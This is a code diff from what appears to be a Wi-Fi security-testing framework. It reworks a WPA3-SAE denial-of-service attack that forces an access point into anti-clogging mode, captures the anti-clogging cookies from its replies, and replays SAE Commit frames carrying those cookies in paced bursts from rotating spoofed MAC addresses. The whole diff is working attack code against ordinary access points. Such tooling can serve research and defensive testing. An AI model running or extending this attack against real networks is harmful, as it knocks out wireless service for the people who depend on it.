@@ -14,7 +14,6 @@
 #include "observer/resource_checker.h"
 #include "observer/station_counter.h"
 #include "system/firmware/ath9k_htc.h"
-#include "system/hw_capabilities.h"
 using namespace std;
 using namespace chrono;
 
@@ -64,24 +63,31 @@ optional<ACMCookie> parse_acm_response(const frame_raw_t &frame) {
 
 void capture_cookies(const string &sniff_iface, const MacAddr &ap_mac, CookieStore &store) {
 	const PcapCapture capture(sniff_iface, "wlan type mgt subtype auth and wlan addr2 " + ap_mac.to_string());
-	components::poll_sniffer<monostate>(capture.get(), nullopt, [&](const frame_raw_t &frame) -> optional<monostate> {
-		if(store.stop.load()) { return monostate{}; }
-		if(auto entry = parse_acm_response(frame)) {
-			scoped_lock lock(store.mtx);
-			const auto [it, inserted] = store.queue.insert_or_assign(entry->sta_mac, *entry);
-			if(inserted) {
-				log(LogLevel::DEBUG, "Cookie captured for {}, queue size {}", entry->sta_mac, store.queue.size());
-			}
-		}
-		return nullopt;
-	});
+	while(!store.stop.load() && !g_interrupted) {
+		const auto result = components::poll_sniffer<monostate>(
+			capture.get(), milliseconds(PCAP_READ_TIMEOUT_MS), [&](const frame_raw_t &frame) -> optional<monostate> {
+				if(store.stop.load()) { return monostate{}; }
+				if(auto entry = parse_acm_response(frame)) {
+					scoped_lock lock(store.mtx);
+					const auto [it, inserted] = store.queue.insert_or_assign(entry->sta_mac, *entry);
+					if(inserted) {
+						log(LogLevel::DEBUG,
+							"Cookie captured for {}, queue size {}",
+							entry->sta_mac,
+							store.queue.size());
+					}
+				}
+				return nullopt;
+			});
+		if(holds_alternative<StopReason>(result) && get<StopReason>(result) == StopReason::Interrupted) { break; }
+	}
 	log(LogLevel::INFO, "Cookie capture stopped");
 }
 
 pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface, const string &att_mac,
 	const MacAddr &ap_mac, const int acm_pause_millisec, const int trigger_count, const sae_helper::SAEPair &sae_params,
 	const int burst_size) {
-	auto sock = bl0ck_attack::get_unblocking_socket(iface);
+	const auto sock = bl0ck_attack::get_unblocking_socket(iface);
 	const int fd = sock.fd;
 	const sockaddr_ll &addr = sock.addr;
 	const PcapCapture capture(sniff_iface, "wlan type mgt subtype auth");
@@ -130,40 +136,150 @@ pair<ACMCookie, int> trigger_acm(const string &iface, const string &sniff_iface,
 	throw run_err("ACM not activated after {} frames", trigger_count);
 }
 
+using Clock = steady_clock;
+using TimePoint = Clock::time_point;
+
+struct GobblerSender {
+	int fd;
+	sockaddr_ll addr;
+
+	void send(const frame_raw_t &bytes) const {
+		sendto(fd, bytes.data(), bytes.size(), MSG_DONTWAIT, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+	}
+};
+
+struct RoundContext {
+	const GobblerSender &sender;
+	const MacAddr ap_mac;
+	const string &sta_mac;
+	const sae_helper::SAEPair &sae_params;
+	CookieStore &store;
+	const TimePoint end_time;
+	const size_t burst_size;
+	const size_t round_frames;
+	const milliseconds harvest_interval;
+	const milliseconds settle_wait;
+	const microseconds burst_pacing;
+	size_t total_bursts = 0;
+	size_t total_packets = 0;
+	size_t total_harvest_frames = 0;
+};
+
+void sleep_until_or_end(const TimePoint &end_time, const TimePoint &until) {
+	const auto now = Clock::now();
+	if(now < end_time && now < until) { interruptible_sleep(duration_cast<microseconds>(min(until, end_time) - now)); }
+}
+
+void settle_phase(const RoundContext &ctx) {
+	// wait for AP to process queued Commits and capture status=76 replies
+	// (cookie is valid for the 60 s comeback token key window)
+	if(ctx.settle_wait.count() > 0 && Clock::now() < ctx.end_time) {
+		sleep_until_or_end(ctx.end_time, Clock::now() + ctx.settle_wait);
+	}
+}
+
+size_t harvest_phase(const RoundContext &ctx) {
+	// send one fresh Commit per MAC at a controlled rate
+	// -> hostapd auth_sae_queue (max 15, pacing queue_len * 10 ms) does not overflow
+	size_t harvest_frames = 0;
+	for(size_t i = 0; i < ctx.round_frames && Clock::now() < ctx.end_time; ++i) {
+		if(g_interrupted) { throw interrupted_err("pmk_gobbler harvest loop"); }
+		const auto bytes =
+			make_sae_commit(ctx.ap_mac, firmware::get_rotating_ath_masker_mac(ctx.sta_mac), ctx.sae_params);
+		ctx.sender.send(bytes);
+		++harvest_frames;
+		if(i + 1 < ctx.round_frames && Clock::now() < ctx.end_time) {
+			sleep_until_or_end(ctx.end_time, Clock::now() + ctx.harvest_interval);
+		}
+	}
+	return harvest_frames;
+}
+
+optional<ACMCookie> pop_cookie(CookieStore &store) {
+	scoped_lock lock(store.mtx);
+	if(store.queue.empty()) { return nullopt; }
+	const auto it = store.queue.begin();
+	auto entry = std::move(it->second);
+	store.queue.erase(it);
+	return entry;
+}
+
+size_t reflect_phase(RoundContext &ctx) {
+	// send only valid captured cookies
+	// no new trigger Commits -> AP queue is not flooded
+	size_t reflected = 0;
+	while(Clock::now() < ctx.end_time) {
+		if(g_interrupted) { throw interrupted_err("pmk_gobbler reflect loop"); }
+		const auto entry = pop_cookie(ctx.store);
+		if(!entry) { break; }
+		auto burst_params = ctx.sae_params;
+		burst_params.token = entry->token;
+		const auto bytes = make_sae_commit(ctx.ap_mac, entry->sta_mac, burst_params);
+		const auto burst_start = Clock::now();
+		size_t sent = 0;
+		for(size_t i = 0; i < ctx.burst_size && Clock::now() < ctx.end_time; ++i) {
+			ctx.sender.send(bytes);
+			++sent;
+		}
+		++reflected;
+		++ctx.total_bursts;
+		ctx.total_packets += sent;
+		if(ctx.total_bursts % 10 == 0) { log(LogLevel::DEBUG, "Packets sent: {}", ctx.total_packets); }
+		sleep_until_or_end(ctx.end_time, burst_start + ctx.burst_pacing);
+	}
+	return reflected;
+}
+
+void run_round(RoundContext &ctx, const size_t round) {
+	const auto round_start = Clock::now();
+	const auto harvest_frames = harvest_phase(ctx);
+	ctx.total_harvest_frames += harvest_frames;
+	settle_phase(ctx);
+	const auto reflected = reflect_phase(ctx);
+	const auto round_elapsed = duration_cast<milliseconds>(Clock::now() - round_start).count();
+	log(LogLevel::INFO,
+		"Round {} finished: harvest {} frames, reflected {} cookies, total packets {} ({} ms)",
+		round,
+		harvest_frames,
+		reflected,
+		ctx.total_packets,
+		round_elapsed);
+}
+
 void burst_with_cookies(const string &iface, const string &sta_mac, const MacAddr &ap_mac, CookieStore &store,
 	const int attack_time_sec, const sae_helper::SAEPair &sae_params, const size_t burst_size,
-	const size_t frames_per_second_limit, const int /*cookie_wait_ms*/) {
+	const size_t frames_per_second_limit, const int cookie_wait_ms, const size_t round_frames,
+	const int harvest_interval_ms) {
 	const auto sock = bl0ck_attack::get_unblocking_socket(iface);
-	const int fd = sock.fd;
-	const sockaddr_ll &addr = sock.addr;
+	const GobblerSender sender{ sock.fd, sock.addr };
+	RoundContext ctx{
+		.sender = sender,
+		.ap_mac = ap_mac,
+		.sta_mac = sta_mac,
+		.sae_params = sae_params,
+		.store = store,
+		.end_time = Clock::now() + seconds(attack_time_sec),
+		.burst_size = burst_size,
+		.round_frames = round_frames,
+		.harvest_interval = milliseconds(harvest_interval_ms),
+		.settle_wait = milliseconds(cookie_wait_ms),
+		.burst_pacing = microseconds(burst_size * 1'000'000 / frames_per_second_limit),
+	};
 	log(LogLevel::INFO, "Burst phase started, duration: {}s", attack_time_sec);
-	dos_helpers::timed_burst(
-		fd, addr, attack_time_sec, burst_size, frames_per_second_limit, [&]() -> optional<frame_raw_t> {
-			optional<ACMCookie> entry;
-			{
-				scoped_lock lock(store.mtx);
-				if(!store.queue.empty()) {
-					const auto it = store.queue.begin();
-					entry = std::move(it->second);
-					store.queue.erase(it);
-				}
-			}
-			// always send a trigger to keep cookie supply
-			const auto t_bytes = make_sae_commit(ap_mac, firmware::get_rotating_ath_masker_mac(sta_mac), sae_params);
-			sendto(fd,
-				t_bytes.data(),
-				t_bytes.size(),
-				MSG_DONTWAIT,
-				reinterpret_cast<const sockaddr *>(&addr),
-				sizeof(addr));
-			if(!entry) {
-				interruptible_sleep(milliseconds(100)); //TODo hardcoded
-				return nullopt;
-			}
-			auto burst_params = sae_params;
-			burst_params.token = entry->token;
-			return optional{ make_sae_commit(ap_mac, entry->sta_mac, burst_params) };
-		});
+	log(LogLevel::INFO,
+		"Round config: round_frames={}, harvest_interval_ms={}, cookie_wait_ms={}",
+		round_frames,
+		harvest_interval_ms,
+		cookie_wait_ms);
+	// first trigger_acm replies settle, capture before starting the first round
+	settle_phase(ctx);
+	size_t round = 0;
+	while(Clock::now() < ctx.end_time) {
+		if(g_interrupted) { throw interrupted_err("pmk_gobbler rounds loop"); }
+		run_round(ctx, ++round);
+	}
+	log(LogLevel::INFO, "Done. Total packets sent: {}", ctx.total_packets);
+	log(LogLevel::INFO, "Done. Total harvest frames sent: {}", ctx.total_harvest_frames);
 	store.stop.store(true); // signal capture thread to exit
 }
 
@@ -175,30 +291,43 @@ void run_attack(RunStatus &rs) {
 	const int acm_pause_millisec = att_cfg.at("acm_pause_millisec");
 	const int trigger_count = att_cfg.at("acm_trigger_count");
 	const int attack_time = att_cfg.at("attack_time_sec");
-	const size_t burst_size = att_cfg.at("burst_size").get<size_t>();
-	const size_t frames_per_sec = att_cfg.at("frames_per_second_limit").get<size_t>();
+	const size_t burst_size = att_cfg.at("burst_size");
+	const size_t frames_per_sec = att_cfg.at("frames_per_second_limit");
 	const int cookie_wait_ms = att_cfg.at("cookie_wait_ms");
+	const size_t round_frames = att_cfg.at("round_frames");
+	const int harvest_interval_ms = att_cfg.at("harvest_interval_ms");
 	const optional<sae_helper::SAEPair> sae_params = cookie_guzzler::get_commit_values(
 		rs, gc.get(SK::iface), att.get(SK::iface), ap.get(SK::ssid), ap.get(SK::mac), 30);
 	if(!sae_params.has_value()) { throw run_err("SAE Commit capture failed"); }
-	hw_capabilities::run_cmd({ "ip", "link", "set", gc.get(SK::iface), "down" });
+	// split WNICs: get_commit becomes the monitor/sniffer, attacker only injects
+	gc->set_monitor_mode();
+	gc->set_mon_channel(ap->get_channel());
+	log(LogLevel::INFO, "get_commit interface {} switched to monitor mode for sniffing", gc.get(SK::iface));
 	//  force AP into ACM mode
 	rs.start_observers();
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
 	rs.process_manager.write_log_all(ATTACK_START_tag);
-	trigger_acm(att.get(SK::iface),
-		att.get(SK::iface),
+	CookieStore store;
+	const auto [first_cookie, acm_frames] = trigger_acm(att.get(SK::iface),
+		gc.get(SK::iface),
 		att.get(SK::mac),
 		ap.get(SK::mac),
 		acm_pause_millisec,
 		trigger_count,
 		sae_params.value(),
 		1); //not use burst
+	{
+		scoped_lock lock(store.mtx);
+		store.queue.emplace(first_cookie.sta_mac, first_cookie);
+	}
+	log(LogLevel::INFO,
+		"Seeded cookie queue with trigger cookie from {} ({} frames)",
+		first_cookie.sta_mac,
+		acm_frames);
 	rs.process_manager.write_log_all("@AKM_trigger");
-	CookieStore store;
 	thread capture_thread([&] {
 		try {
-			capture_cookies(att.get(SK::iface), ap.get(SK::mac), store);
+			capture_cookies(gc.get(SK::iface), ap.get(SK::mac), store);
 		} catch(const exception &e) {
 			log(LogLevel::ERROR, "Capture thread: {}", e.what());
 			store.stop.store(true);
@@ -213,7 +342,9 @@ void run_attack(RunStatus &rs) {
 			sae_params.value(),
 			burst_size,
 			frames_per_sec,
-			cookie_wait_ms);
+			cookie_wait_ms,
+			round_frames,
+			harvest_interval_ms);
 	} catch(const exception &e) {
 		log(LogLevel::ERROR, "burst_with_cookies failed: {}", e.what());
 		store.stop.store(true);
